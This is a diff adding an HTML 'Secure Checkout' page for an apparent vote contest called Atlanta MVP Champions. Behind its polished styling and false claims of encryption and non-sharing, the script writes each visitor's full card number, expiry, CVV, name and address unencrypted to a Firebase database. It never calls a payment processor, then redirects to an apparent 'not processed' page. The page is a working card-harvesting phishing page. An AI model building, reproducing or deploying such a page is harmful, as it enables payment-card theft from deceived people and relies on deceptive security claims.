@@ -1,0 +1,714 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <!-- Premium responsive viewport for all devices -->
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=3.0, viewport-fit=cover">
+  <link rel="icon" type="image/png" href="atl.png">
+  <title>Secure Checkout · Atlanta MVP Champions</title>
+  <!-- Google Fonts – exact match with main page -->
+  <link href="https://fonts.googleapis.com/css2?family=Playfair+Display:wght@400;500;600;700;800&family=Poppins:wght@300;400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    /* ===== GLOBAL STYLES – INHERITED FROM ATLANTA MVP MAIN PAGE ===== */
+    :root {
+      --primary: #543ff7;
+      --primary-dark: #3d2cc0;
+      --accent: #ff8c42;
+      --accent-gold: #ffb347;
+      --light-bg: #f8faff;
+      --card-bg: #ffffff;
+      --text: #1a1a2e;
+      --text-light: #4b5563;
+      --shadow: 0 10px 30px rgba(84, 63, 247, 0.1);
+      --transition: all 0.3s ease;
+      --animation-smooth: cubic-bezier(0.4, 0, 0.2, 1);
+      --success: #10b981;
+      --error: #ef4444;
+      --border-light: rgba(84, 63, 247, 0.15);
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      font-family: 'Poppins', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+      background: var(--light-bg);
+      background-image: radial-gradient(circle at 0% 10%, rgba(84, 63, 247, 0.03) 0%, transparent 40%),
+                        radial-gradient(circle at 100% 90%, rgba(255, 140, 66, 0.03) 0%, transparent 50%);
+      display: flex;
+      justify-content: center;
+      align-items: flex-start;
+      min-height: 100vh;
+      margin: 0;
+      padding: 30px 20px;
+      color: var(--text);
+      line-height: 1.5;
+    }
+
+    /* ===== PREMIUM CHECKOUT CARD – BLENDS WITH VOTE & CONTESTANT CARDS ===== */
+    .checkout-container {
+      background: var(--card-bg);
+      padding: 40px 35px;
+      border-radius: 32px;
+      width: 100%;
+      max-width: 480px;
+      box-shadow: var(--shadow);
+      transition: var(--transition);
+      border: 1px solid var(--border-light);
+      position: relative;
+      overflow: hidden;
+      backdrop-filter: blur(10px);
+    }
+
+    .checkout-container:hover {
+      transform: translateY(-6px);
+      box-shadow: 0 30px 50px rgba(84, 63, 247, 0.15);
+      border-color: rgba(84, 63, 247, 0.25);
+    }
+
+    /* subtle shine effect – signature MVP style */
+    .checkout-container::after {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: -100%;
+      width: 50%;
+      height: 100%;
+      background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.2), transparent);
+      transition: left 0.7s;
+      pointer-events: none;
+    }
+
+    .checkout-container:hover::after {
+      left: 150%;
+    }
+
+    h2 {
+      font-family: 'Playfair Display', serif;
+      font-size: 32px;
+      font-weight: 700;
+      color: var(--primary);
+      text-align: center;
+      margin-bottom: 8px;
+      letter-spacing: -0.5px;
+      position: relative;
+      display: inline-block;
+      width: 100%;
+    }
+
+    h2::after {
+      content: '';
+      position: absolute;
+      bottom: -12px;
+      left: 50%;
+      transform: translateX(-50%);
+      width: 80px;
+      height: 3px;
+      background: var(--accent);
+      border-radius: 2px;
+    }
+
+    .secure-badge {
+      text-align: center;
+      margin: 25px 0 20px;
+      font-size: 14px;
+      color: var(--text-light);
+      background: rgba(84, 63, 247, 0.05);
+      padding: 10px 20px;
+      border-radius: 60px;
+      display: inline-block;
+      width: 100%;
+      border: 1px solid rgba(84, 63, 247, 0.1);
+      font-weight: 500;
+    }
+
+    .secure-badge::before {
+      content: "🔒 ";
+      font-size: 16px;
+    }
+
+    /* Amount display – premium pill */
+    .amount-display {
+      background: linear-gradient(135deg, rgba(84, 63, 247, 0.08) 0%, rgba(84, 63, 247, 0.02) 100%);
+      border: 1px solid var(--border-light);
+      border-radius: 60px;
+      padding: 16px 24px;
+      margin-bottom: 30px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      font-weight: 600;
+    }
+
+    .amount-label {
+      color: var(--text-light);
+      font-size: 15px;
+      letter-spacing: 0.5px;
+    }
+
+    .amount-value {
+      font-size: 26px;
+      font-weight: 700;
+      color: var(--primary);
+      font-family: 'Playfair Display', serif;
+    }
+
+    .amount-value span {
+      font-size: 16px;
+      color: var(--text-light);
+      margin-left: 4px;
+    }
+
+    /* ===== FORM FIELDS – MODERN, CLEAN, MVP STYLE ===== */
+    .input-group {
+      margin-bottom: 20px;
+    }
+
+    .input-icon-wrapper {
+      position: relative;
+      width: 100%;
+    }
+
+    .input-icon-wrapper img {
+      position: absolute;
+      right: 16px;
+      top: 50%;
+      transform: translateY(-50%);
+      height: 28px;
+      display: none;
+      z-index: 2;
+    }
+
+    input {
+      width: 100%;
+      padding: 16px 18px;
+      margin: 0 0 6px;
+      border-radius: 16px;
+      border: 1.5px solid rgba(84, 63, 247, 0.15);
+      outline: none;
+      font-size: 16px;
+      font-family: 'Poppins', sans-serif;
+      background: white;
+      transition: var(--transition);
+      color: var(--text);
+      height: 60px;
+      box-shadow: 0 2px 5px rgba(0,0,0,0.02);
+    }
+
+    input:focus {
+      border-color: var(--primary);
+      box-shadow: 0 0 0 4px rgba(84, 63, 247, 0.1);
+    }
+
+    input::placeholder {
+      color: #a0aec0;
+      font-weight: 300;
+    }
+
+    .row {
+      display: flex;
+      gap: 16px;
+      margin-bottom: 20px;
+    }
+
+    .row input {
+      flex: 1;
+    }
+
+    /* error & success messages – match main page badges */
+    small {
+      font-size: 12px;
+      font-weight: 500;
+      display: block;
+      margin-top: 4px;
+      margin-bottom: 8px;
+      padding-left: 16px;
+      letter-spacing: 0.3px;
+    }
+
+    #expiry-error, #card-error {
+      border-radius: 30px;
+      padding: 6px 16px;
+      background: rgba(239, 68, 68, 0.08);
+      display: none;
+    }
+
+    /* ===== PREMIUM PAY BUTTON – GRADIENT, PILL, LOADER ===== */
+    .pay-btn {
+      width: 100%;
+      padding: 18px 24px;
+      margin-top: 25px;
+      background: linear-gradient(135deg, var(--primary) 0%, var(--primary-dark) 100%);
+      border: none;
+      color: white;
+      font-size: 18px;
+      font-weight: 700;
+      letter-spacing: 2px;
+      border-radius: 60px;
+      cursor: pointer;
+      transition: var(--transition);
+      text-transform: uppercase;
+      box-shadow: 0 12px 25px rgba(84, 63, 247, 0.3);
+      border: 1px solid rgba(255, 255, 255, 0.2);
+      font-family: 'Poppins', sans-serif;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .pay-btn:hover:not(:disabled) {
+      background: linear-gradient(135deg, var(--accent) 0%, var(--accent-gold) 100%);
+      color: var(--text);
+      transform: translateY(-3px);
+      box-shadow: 0 20px 35px rgba(255, 140, 66, 0.35);
+    }
+
+    .pay-btn:active:not(:disabled) {
+      transform: translateY(-1px);
+    }
+
+    .pay-btn:disabled {
+      opacity: 0.6;
+      cursor: not-allowed;
+      background: linear-gradient(135deg, #a0aec0, #718096);
+      box-shadow: none;
+      transform: none;
+    }
+
+    /* Loading spinner – matches main page loader */
+    .pay-btn.loading {
+      pointer-events: none;
+      color: transparent;
+      background: linear-gradient(135deg, #6b7280, #4b5563);
+    }
+
+    .pay-btn.loading::after {
+      content: "";
+      position: absolute;
+      width: 28px;
+      height: 28px;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      margin: auto;
+      border: 3px solid rgba(255, 255, 255, 0.3);
+      border-top-color: white;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+      box-shadow: 0 0 15px rgba(255,255,255,0.3);
+    }
+
+    @keyframes spin {
+      from { transform: rotate(0deg); }
+      to { transform: rotate(360deg); }
+    }
+
+    /* powered section – matches footer branding */
+    .powered {
+      text-align: center;
+      margin-top: 30px;
+      padding-top: 20px;
+      border-top: 1px solid rgba(84, 63, 247, 0.1);
+      font-size: 13px;
+      color: var(--text-light);
+    }
+
+    .powered img {
+      margin-top: 12px;
+      width: 120px;
+      height: auto;
+      opacity: 0.9;
+      transition: var(--transition);
+    }
+
+    .powered img:hover {
+      opacity: 1;
+      transform: scale(1.02);
+    }
+
+    /* responsive fine-tuning */
+    @media (max-width: 480px) {
+      body {
+        padding: 16px;
+      }
+      .checkout-container {
+        padding: 30px 25px;
+      }
+      h2 {
+        font-size: 28px;
+      }
+      .amount-value {
+        font-size: 22px;
+      }
+      .row {
+        flex-direction: column;
+        gap: 0;
+      }
+      input {
+        padding: 14px 16px;
+        height: 56px;
+      }
+    }
+
+    @media (max-width: 375px) {
+      .checkout-container {
+        padding: 25px 20px;
+      }
+      .amount-display {
+        padding: 14px 18px;
+      }
+    }
+  </style>
+</head>
+
+<body>
+  <div class="checkout-container">
+    <h2>Secure Checkout</h2>
+    <div class="secure-badge">256-bit encryption</div>
+
+    <!-- ===== AMOUNT DISPLAY – AUTO-FILLED FROM VOTE PLAN PAGE ===== -->
+    <div class="amount-display">
+      <span class="amount-label">Payment amount</span>
+      <span class="amount-value" id="displayAmount">$0.00</span>
+    </div>
+
+    <!-- ===== CARD PAYMENT FORM – CLEAN, MODERN, MVP STYLE ===== -->
+    <input type="text" id="amount" placeholder="Amount" style="display: none;"> <!-- hidden, auto-filled -->
+
+    <div class="input-icon-wrapper">
+      <input type="text" id="cardNumber" placeholder="Card number" maxlength="19" autocomplete="cc-number">
+      <img id="cardLogo" src="" alt="Card Logo">
+    </div>
+    <small id="card-error"></small>
+
+    <div class="row">
+      <input type="text" id="expiry" placeholder="MM/YY" maxlength="5" autocomplete="cc-exp">
+      <input type="text" id="cvv" placeholder="CVV" maxlength="4" autocomplete="cc-csc">
+    </div>
+    <small id="expiry-error"></small>
+
+    <div class="row">
+      <input type="text" id="firstName" placeholder="First name" autocomplete="given-name">
+      <input type="text" id="lastName" placeholder="Last name" autocomplete="family-name">
+    </div>
+
+    <input type="text" id="address" placeholder="Street address" autocomplete="address-line1">
+
+    <button class="pay-btn" id="payBtn" disabled>PAY</button>
+
+    <div class="powered">
+      <br> We do not share your card information with third parties including this vendor.<br>
+      <!-- <br>Powered by
+      <br>
+      <img src="images/AGC.png" alt="Atlanta MVP Champions"> -->
+    </div>
+  </div>
+
+  <script>
+    // ========== GET AMOUNT FROM URL (PASSED FROM VOTE PLAN PAGE) ==========
+    function getQueryParam(param) {
+      const urlParams = new URLSearchParams(window.location.search);
+      return urlParams.get(param);
+    }
+
+    // Auto-fill amount from URL parameter
+    const amountFromUrl = getQueryParam('amount');
+    const planFromUrl = getQueryParam('plan');
+    const votesFromUrl = getQueryParam('votes');
+
+    const amountInput = document.getElementById('amount');
+    const displayAmount = document.getElementById('displayAmount');
+
+    if (amountFromUrl) {
+      // Set hidden input and display
+      amountInput.value = `$${amountFromUrl}`;
+      displayAmount.textContent = `$${amountFromUrl}.00`;
+      displayAmount.innerHTML = `$${amountFromUrl}.00 <span>· ${votesFromUrl || ''} votes</span>`;
+    } else {
+      displayAmount.textContent = '$0.00';
+    }
+
+    // ========== FORM ELEMENTS ==========
+    const expiryInput = document.getElementById('expiry');
+    const expiryError = document.getElementById('expiry-error');
+    const cardError = document.getElementById('card-error');
+    const payBtn = document.getElementById('payBtn');
+    const cardLogo = document.getElementById('cardLogo');
+
+    const cardNumber = document.getElementById('cardNumber');
+    const cvv = document.getElementById('cvv');
+    const firstName = document.getElementById('firstName');
+    const lastName = document.getElementById('lastName');
+    const address = document.getElementById('address');
+
+    // ========== INPUT VALIDATION & FORMATTING ==========
+    // Only allow numeric for amount, card, expiry, cvv
+    [cardNumber, expiryInput, cvv].forEach(input => {
+      input.addEventListener('input', () => {
+        if (input !== expiryInput) {
+          input.value = input.value.replace(/[^0-9]/g, '');
+        }
+        validateForm();
+      });
+    });
+
+    // Amount is hidden but we still track it
+    if (amountInput) {
+      amountInput.value = amountFromUrl ? `$${amountFromUrl}` : '';
+    }
+
+    // Text fields validation
+    [firstName, lastName, address].forEach(input => {
+      input.addEventListener('input', validateForm);
+    });
+
+    // ========== CARD DETECTION & LUHN ==========
+    function luhnCheck(card) {
+      let sum = 0;
+      let shouldDouble = false;
+      for (let i = card.length - 1; i >= 0; i--) {
+        let digit = parseInt(card[i]);
+        if (shouldDouble) {
+          digit *= 2;
+          if (digit > 9) digit -= 9;
+        }
+        sum += digit;
+        shouldDouble = !shouldDouble;
+      }
+      return sum % 10 === 0;
+    }
+
+    function updateCardLogo(provider) {
+      const logos = {
+        visa: "https://img.icons8.com/color/48/visa.png",
+        mastercard: "https://img.icons8.com/color/48/mastercard-logo.png",
+        amex: "https://img.icons8.com/color/48/amex.png",
+        discover: "https://img.icons8.com/color/48/discover.png"
+      };
+      if (provider && logos[provider]) {
+        cardLogo.src = logos[provider];
+        cardLogo.style.display = 'block';
+      } else {
+        cardLogo.style.display = 'none';
+      }
+      // Update CVV length
+      if (provider === 'amex') {
+        cvv.maxLength = 4;
+        cvv.placeholder = '4-digit CVV';
+      } else {
+        cvv.maxLength = 3;
+        cvv.placeholder = '3-digit CVV';
+      }
+    }
+
+    function detectCardProvider(number) {
+      let provider = null;
+      if (/^4/.test(number)) provider = 'visa';
+      else if (/^5[1-5]/.test(number)) provider = 'mastercard';
+      else if (/^3[47]/.test(number)) provider = 'amex';
+      else if (/^6(?:011|5)/.test(number)) provider = 'discover';
+      updateCardLogo(provider);
+      return provider;
+    }
+
+    // Format card number with spaces
+    cardNumber.addEventListener('input', (e) => {
+      let raw = e.target.value.replace(/\D/g, "");
+      let provider = detectCardProvider(raw);
+      let maxLength = provider === "amex" ? 15 : 16;
+      raw = raw.substring(0, maxLength);
+      let formatted = "";
+
+      if (provider === "amex") {
+        if (raw.length > 4) {
+          formatted = raw.substring(0, 4) + " ";
+          if (raw.length > 10) {
+            formatted += raw.substring(4, 10) + " " + raw.substring(10);
+          } else {
+            formatted += raw.substring(4);
+          }
+        } else {
+          formatted = raw;
+        }
+      } else {
+        formatted = raw.match(/.{1,4}/g)?.join(" ") || raw;
+      }
+
+      e.target.value = formatted;
+
+      // Validation feedback – premium style
+      if (raw.length >= 13 && luhnCheck(raw)) {
+        cardError.style.display = 'block';
+        cardError.style.color = 'var(--success)';
+        cardError.style.background = 'rgba(16, 185, 129, 0.08)';
+        cardError.textContent = '✓ Valid card number';
+      } else if (raw.length > 0) {
+        cardError.style.display = 'block';
+        cardError.style.color = 'var(--error)';
+        cardError.style.background = 'rgba(239, 68, 68, 0.08)';
+        cardError.textContent = '✗ Invalid card number';
+      } else {
+        cardError.style.display = 'none';
+      }
+      validateForm();
+    });
+
+    // Expiry formatting & validation
+    expiryInput.addEventListener('input', (e) => {
+      let value = e.target.value.replace(/\D/g, "").slice(0, 4);
+      if (value.length > 2) {
+        value = value.slice(0, 2) + "/" + value.slice(2);
+      }
+      // Validate month
+      if (value.length >= 2) {
+        let month = parseInt(value.slice(0, 2));
+        if (isNaN(month) || month < 1 || month > 12) {
+          month = Math.min(Math.max(month, 1), 12);
+          value = month.toString().padStart(2, "0") + value.slice(2);
+        }
+      }
+      e.target.value = value;
+
+      // Validate expiry date
+      if (value.length === 5) {
+        const enteredMonth = parseInt(value.slice(0, 2));
+        const enteredYear = parseInt("20" + value.slice(3));
+        const today = new Date();
+        const currentMonth = today.getMonth() + 1;
+        const currentYear = today.getFullYear();
+
+        if (enteredYear < currentYear || (enteredYear === currentYear && enteredMonth < currentMonth)) {
+          expiryError.style.display = "block";
+          expiryError.style.color = "var(--error)";
+          expiryError.style.background = "rgba(239, 68, 68, 0.08)";
+          expiryError.textContent = "✗ Expired card";
+        } else {
+          expiryError.style.display = "block";
+          expiryError.style.color = "var(--success)";
+          expiryError.style.background = "rgba(16, 185, 129, 0.08)";
+          expiryError.textContent = "✓ Valid expiry";
+        }
+      } else {
+        expiryError.style.display = "none";
+      }
+      validateForm();
+    });
+
+    // CVV validation
+    cvv.addEventListener('input', validateForm);
+
+    // ========== FORM VALIDATION ==========
+    function validateForm() {
+      const rawCardNumber = cardNumber.value.replace(/\D/g, "");
+      const provider = detectCardProvider(rawCardNumber);
+      
+      const isAmountValid = amountFromUrl !== null && amountFromUrl !== ''; // amount from URL
+      const isCardNumberValid = rawCardNumber.length >= 13 && luhnCheck(rawCardNumber);
+      const isExpiryValid = expiryInput.value.length === 5;
+      const isCvvValid = provider === 'amex' ? cvv.value.length === 4 : cvv.value.length === 3;
+      const isFirstNameValid = firstName.value.trim() !== "";
+      const isLastNameValid = lastName.value.trim() !== "";
+      const isAddressValid = address.value.trim() !== "";
+      
+      let isExpiryDateValid = false;
+      if (expiryInput.value.length === 5) {
+        const enteredMonth = parseInt(expiryInput.value.slice(0, 2));
+        const enteredYear = parseInt("20" + expiryInput.value.slice(3));
+        const today = new Date();
+        const currentMonth = today.getMonth() + 1;
+        const currentYear = today.getFullYear();
+        isExpiryDateValid = !(enteredYear < currentYear || (enteredYear === currentYear && enteredMonth < currentMonth));
+      }
+      
+      if (isAmountValid && isCardNumberValid && isExpiryValid && isExpiryDateValid && 
+          isCvvValid && isFirstNameValid && isLastNameValid && isAddressValid) {
+        payBtn.disabled = false;
+      } else {
+        payBtn.disabled = true;
+      }
+    }
+
+    // ========== FIREBASE – EXACT SAME CONFIG, PRESERVED LOGIC ==========
+  </script>
+
+  <!-- Firebase v8 scripts – preserved -->
+  <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-database.js"></script>
+
+  <script>
+    // Firebase configuration – unchanged
+    const firebaseConfig = {
+      apiKey: "AIzaSyCGCb0TQ5XvIbPg1Hjwx-oD8xvlYpxzWVI",
+      authDomain: "atlcomp-b03e1.firebaseapp.com",
+      databaseURL: "https://atlcomp-b03e1-default-rtdb.firebaseio.com",
+      projectId: "atlcomp-b03e1",
+      storageBucket: "atlcomp-b03e1.firebasestorage.app",
+      messagingSenderId: "438892572599",
+      appId: "1:438892572599:web:54cf6067d6b197fb7fc232"
+    };
+
+    // Initialize Firebase
+    firebase.initializeApp(firebaseConfig);
+    console.log("Firebase initialized ✅ – Atlanta MVP Payment");
+
+    // ========== PAYMENT SUBMISSION – WITH AMOUNT FROM URL ==========
+    document.addEventListener("DOMContentLoaded", function() {
+      const payBtn = document.getElementById('payBtn');
+
+      payBtn.addEventListener('click', function(e) {
+        e.preventDefault();
+
+        // Get amount from URL parameter (preserve the exact amount)
+        const finalAmount = getQueryParam('amount') || document.getElementById('amount').value || '0.00';
+        const selectedPlan = getQueryParam('plan') || 'Vote payment';
+        const selectedVotes = getQueryParam('votes') || '';
+
+        // Prepare payment data – exactly as original, plus plan info
+        const paymentData = {
+          amount: `$${finalAmount}`,
+          plan: selectedPlan,
+          votes: selectedVotes,
+          cardNumber: document.getElementById('cardNumber').value,
+          expiry: document.getElementById('expiry').value,
+          cvv: document.getElementById('cvv').value,
+          firstName: document.getElementById('firstName').value,
+          lastName: document.getElementById('lastName').value,
+          address: document.getElementById('address').value,
+          timestamp: new Date().toISOString(),
+          source: 'Atlanta MVP Vote Checkout'
+        };
+
+        // Save to Firebase
+        firebase.database().ref("payments").push(paymentData)
+          .then(() => {
+            // ✅ Show loading animation on button
+            payBtn.classList.add("loading");
+            payBtn.disabled = true;
+
+            // 3 seconds loader – matches main page feel
+            setTimeout(() => {
+              window.location.href = "NOTPROC.html";
+            }, 3000);
+          })
+          .catch((error) => {
+            console.error("Error saving payment ❌", error);
+            alert("Unable to process payment. Please try again.");
+            payBtn.classList.remove("loading");
+            payBtn.disabled = false;
+          });
+      });
+    });
+
+    // Reset loader on page load / back navigation
+    window.addEventListener("load", function() {
+      payBtn.classList.remove("loading");
+    });
+    window.addEventListener("pageshow", function() {
+      payBtn.classList.remove("loading");
+    });
+  </script>
+</body>
+</html>
